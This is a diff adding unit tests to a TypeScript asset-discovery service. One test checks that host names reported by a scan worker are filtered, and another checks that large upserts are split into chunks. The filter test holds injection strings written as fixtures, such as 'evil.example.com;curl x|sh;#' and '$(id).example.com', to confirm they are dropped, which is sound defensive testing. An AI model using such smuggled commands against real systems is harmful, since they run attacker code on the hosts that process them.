@@ -23,6 +23,7 @@ import { Vulnerability } from '../vulnerabilities/entities/vulnerability.entity'
 import { scanScopeKey } from '../vulnerabilities/vulnerability-lifecycle';
 import { WorkspacesService } from '../workspaces/workspaces.service';
 import {
+  ASSET_UPSERT_CHUNK_SIZE,
   DataAdapterService,
   mergeDnsRecords,
   rescanConflictClause,
@@ -450,10 +451,65 @@ describe('DataAdapterService', () => {
       expect(mockQueryRunner.rollbackTransaction).toHaveBeenCalled();
       expect(mockQueryRunner.release).toHaveBeenCalled();
     });
+    it('drops malformed and out-of-scope host names reported by the worker', async () => {
+      mockDataSource.createQueryRunner.mockReturnValue(mockQueryRunner);
+      mockQueryRunner.manager
+        .createQueryBuilder()
+        .execute.mockResolvedValue({ identifiers: [] });
+      mockWorkspacesService.getWorkspaceIdByTargetId.mockResolvedValue(
+        'workspace-id',
+      );
+      mockWorkspacesService.getWorkspaceConfigValue.mockResolvedValue({
+        isAutoEnableAssetAfterDiscovered: true,
+      });
+
+      const hostile = [
+        { value: 'ok.example.com', dnsRecords: {} },
+        { value: 'evil.example.com;curl x|sh;#', dnsRecords: {} },
+        { value: '$(id).example.com', dnsRecords: {} },
+        { value: 'internal.corp', dnsRecords: {} },
+        { value: 'notexample.com', dnsRecords: {} },
+        { value: '*.example.com', dnsRecords: {} },
+      ] as unknown as Asset[];
+
+      await service.subdomains({ data: hostile, job: mockJob });
+
+      const qb = mockQueryRunner.manager.createQueryBuilder();
+      expect(qb.values).toHaveBeenCalledWith([
+        expect.objectContaining({ value: 'ok.example.com' }),
+      ]);
+    });
   });
 
   describe('upsertAssetsByTargetId', () => {
     const targetId = 'target-id';
+
+    it('splits a large batch into bounded statements', async () => {
+      mockWorkspaceConfigs();
+      mockQueryRunner.manager
+        .createQueryBuilder()
+        .execute.mockResolvedValue({ identifiers: [] });
+      mockQueryRunner.manager
+        .createQueryBuilder()
+        .getRawMany.mockResolvedValue([]);
+      const many = Array.from(
+        { length: ASSET_UPSERT_CHUNK_SIZE * 2 + 1 },
+        (_, i) => ({ value: `h${i}.example.com`, dnsRecords: {} }),
+      );
+
+      await service.upsertAssetsByTargetId(targetId, many);
+
+      const qb = mockQueryRunner.manager.createQueryBuilder();
+      const sizes = (
+        qb.values.mock.calls as Array<[Array<unknown>]>
+      ).map(([rows]) => rows.length);
+      expect(sizes).toEqual([
+        ASSET_UPSERT_CHUNK_SIZE,
+        ASSET_UPSERT_CHUNK_SIZE,
+        1,
+      ]);
+      expect(mockQueryRunner.commitTransaction).toHaveBeenCalled();
+    });
 
     const assets = [
       { value: 'sub1.example.com', dnsRecords: { A: ['192.0.2.1'] } },
